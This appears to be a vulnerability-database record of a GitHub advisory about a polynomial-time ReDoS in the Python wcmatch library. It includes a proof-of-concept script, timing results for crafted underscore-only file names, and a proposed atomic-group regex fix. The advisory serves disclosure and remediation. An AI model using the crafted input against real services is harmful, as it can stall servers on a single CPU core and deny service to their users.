@@ -1,0 +1,176 @@
+advisory_id: GHSA-53pm-wgxf-c6qf
+datasource_id: github_osv/GHSA-53pm-wgxf-c6qf
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-53pm-wgxf-c6qf/GHSA-53pm-wgxf-c6qf.json
+aliases:
+  - CVE-2026-132276
+summary: |
+  wcmatch: Polynomial-time ReDoS when matching untrusted names against multi-star patterns (default flags)
+  # Summary
+
+  With default flags, a pattern that contains several `*` wildcards takes polynomial time, O(n^k) for k stars, to reject a crafted file name. The pattern is an ordinary developer constant such as `*_*_*_*_*.csv`; only the string being matched comes from the attacker. A 255-byte file name (the maximum on common filesystems) takes 73 s with `fnmatch.fnmatch()` and 86 s with `glob.globmatch()`. The standard library's `fnmatch` handles the same input in under a millisecond.
+
+  This is different from GHSA-84v8-qmgq-9g88: that advisory covers extglob patterns, while this case needs no flags and no attacker-controlled pattern.
+
+  # Details
+
+  Every `*` is translated to a lazy `.*?` (`_STAR`, `wcmatch/_wcparse.py:212`; `_PATH_STAR` `[^/]*?`, `:218`), which is emitted in `_handle_star` (`:1405-1424`):
+
+  ```text
+  *_*_*_*_*.csv  ->  ^(?s:(?=.)(?![.]).*?_.*?_.*?_.*?_.*?\.csv)$
+  ```
+
+  When the subject consists of many `_` and does not end in `.csv`, the regex engine tries every way of splitting it between the stars. CPython fixed the same problem in its own `fnmatch` (bpo-40480) by making every star segment except the last one atomic.
+
+  # PoC
+
+  ```python
+  import time, fnmatch as std
+  from wcmatch import fnmatch, glob
+
+  for pat, n in [('*_*_*_*.csv', 255), ('*_*_*_*.csv', 400), ('*_*_*_*_*.csv', 150),
+                 ('*_*_*_*_*.csv', 200), ('*_*_*_*_*.csv', 255)]:
+      name = '_' * n
+      t = time.perf_counter(); fnmatch.fnmatch(name, pat); w = time.perf_counter() - t
+      t = time.perf_counter(); std.fnmatchcase(name, pat); s = time.perf_counter() - t
+      print(f'{pat:15} len={n}  wcmatch={w:.3f}s  stdlib={s:.5f}s')
+
+  t = time.perf_counter(); glob.globmatch('uploads/' + '_' * 255, 'uploads/*_*_*_*_*.csv')
+  print(f'globmatch {time.perf_counter() - t:.2f}s')
+  ```
+
+  wcmatch 11.1, CPython 3.13, macOS:
+
+  ```text
+  *_*_*_*.csv     len=255  wcmatch=1.412s   stdlib=0.00001s
+  *_*_*_*.csv     len=400  wcmatch=8.599s   stdlib=0.00004s
+  *_*_*_*_*.csv   len=150  wcmatch=5.333s   stdlib=0.00003s
+  *_*_*_*_*.csv   len=200  wcmatch=22.415s  stdlib=0.00007s
+  *_*_*_*_*.csv   len=255  wcmatch=72.732s  stdlib=0.00047s
+  globmatch 85.75s
+  ```
+
+  `glob.glob('*_*_*_*.csv', root_dir=d)` on a real directory that contains one file named `'_' * 255` takes 1.7 s.
+
+  # Impact
+
+  Applications that match untrusted names against multi-star patterns can be blocked on a single CPU core for minutes per name. Examples: upload handlers, archive or object-store key filters, and `glob`/`WcMatch` scans of directories where other users can create files. No authentication is needed.
+
+  # Fix
+
+  Emit every star segment except the last one as an atomic group, as the standard library does. On Python 3.11 and later use `(?>.*?_)`; on 3.10 use the lookahead/backreference form from `fnmatch._join_translated_parts`. For example:
+
+  ```text
+  ^(?s:(?=.)(?![.])(?>.*?_)(?>.*?_)(?>.*?_)(?>.*?_).*?\.csv)$
+  ```
+
+  This rejects the 255-byte name in under 1 ms. On my spot-check inputs it gives the same results as the current regex. The same change applies to `_PATH_STAR`.
+impacted_packages:
+  - purl: pkg:pypi/wcmatch
+    affected_versions: vers:pypi/<=11.1
+    fixed_versions: vers:pypi/11.2
+    affected_packages:
+      - pkg:pypi/wcmatch@1.0
+      - pkg:pypi/wcmatch@1.0.1
+      - pkg:pypi/wcmatch@1.0.2
+      - pkg:pypi/wcmatch@2.0
+      - pkg:pypi/wcmatch@2.0.1
+      - pkg:pypi/wcmatch@2.0.2
+      - pkg:pypi/wcmatch@2.0.3
+      - pkg:pypi/wcmatch@2.1
+      - pkg:pypi/wcmatch@2.2
+      - pkg:pypi/wcmatch@2.2.1
+      - pkg:pypi/wcmatch@3.0
+      - pkg:pypi/wcmatch@3.0.1
+      - pkg:pypi/wcmatch@3.0.2
+      - pkg:pypi/wcmatch@4.0
+      - pkg:pypi/wcmatch@4.0.1
+      - pkg:pypi/wcmatch@4.1
+      - pkg:pypi/wcmatch@4.2
+      - pkg:pypi/wcmatch@4.3
+      - pkg:pypi/wcmatch@4.3.1
+      - pkg:pypi/wcmatch@5.0
+      - pkg:pypi/wcmatch@5.0.1
+      - pkg:pypi/wcmatch@5.0.2
+      - pkg:pypi/wcmatch@5.0.3
+      - pkg:pypi/wcmatch@5.1
+      - pkg:pypi/wcmatch@6.0
+      - pkg:pypi/wcmatch@6.0.1
+      - pkg:pypi/wcmatch@6.0.2
+      - pkg:pypi/wcmatch@6.0.3
+      - pkg:pypi/wcmatch@6.1
+      - pkg:pypi/wcmatch@7.0
+      - pkg:pypi/wcmatch@7.0.1
+      - pkg:pypi/wcmatch@7.1
+      - pkg:pypi/wcmatch@7.2
+      - pkg:pypi/wcmatch@8.0
+      - pkg:pypi/wcmatch@8.0.1
+      - pkg:pypi/wcmatch@8.1
+      - pkg:pypi/wcmatch@8.1.1
+      - pkg:pypi/wcmatch@8.1.2
+      - pkg:pypi/wcmatch@8.2
+      - pkg:pypi/wcmatch@8.3
+      - pkg:pypi/wcmatch@8.4
+      - pkg:pypi/wcmatch@8.4.1
+      - pkg:pypi/wcmatch@8.5
+      - pkg:pypi/wcmatch@8.5.1
+      - pkg:pypi/wcmatch@8.5.2
+      - pkg:pypi/wcmatch@9.0
+      - pkg:pypi/wcmatch@10.0
+      - pkg:pypi/wcmatch@10.1
+      - pkg:pypi/wcmatch@10.2
+      - pkg:pypi/wcmatch@10.2.1
+      - pkg:pypi/wcmatch@11.0
+      - pkg:pypi/wcmatch@11.0.1
+      - pkg:pypi/wcmatch@11.1
+    fixed_packages:
+      - pkg:pypi/wcmatch@11.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/facelessuser/wcmatch
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/facelessuser/wcmatch
+        commit: 83491aadde57780330f993620083e979f645c80c
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.9'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-53pm-wgxf-c6qf/GHSA-53pm-wgxf-c6qf.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-1333
+references:
+  - url: https://github.com/facelessuser/wcmatch
+    reference_type:
+    reference_id:
+  - url: https://github.com/facelessuser/wcmatch/commit/83491aadde57780330f993620083e979f645c80c
+    reference_type:
+    reference_id:
+  - url: https://github.com/facelessuser/wcmatch/releases/tag/11.2
+    reference_type:
+    reference_id:
+  - url: https://github.com/facelessuser/wcmatch/security/advisories/GHSA-53pm-wgxf-c6qf
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-132276
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-11-20 23:49:18+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.3'
+  risk_score: '2.6'
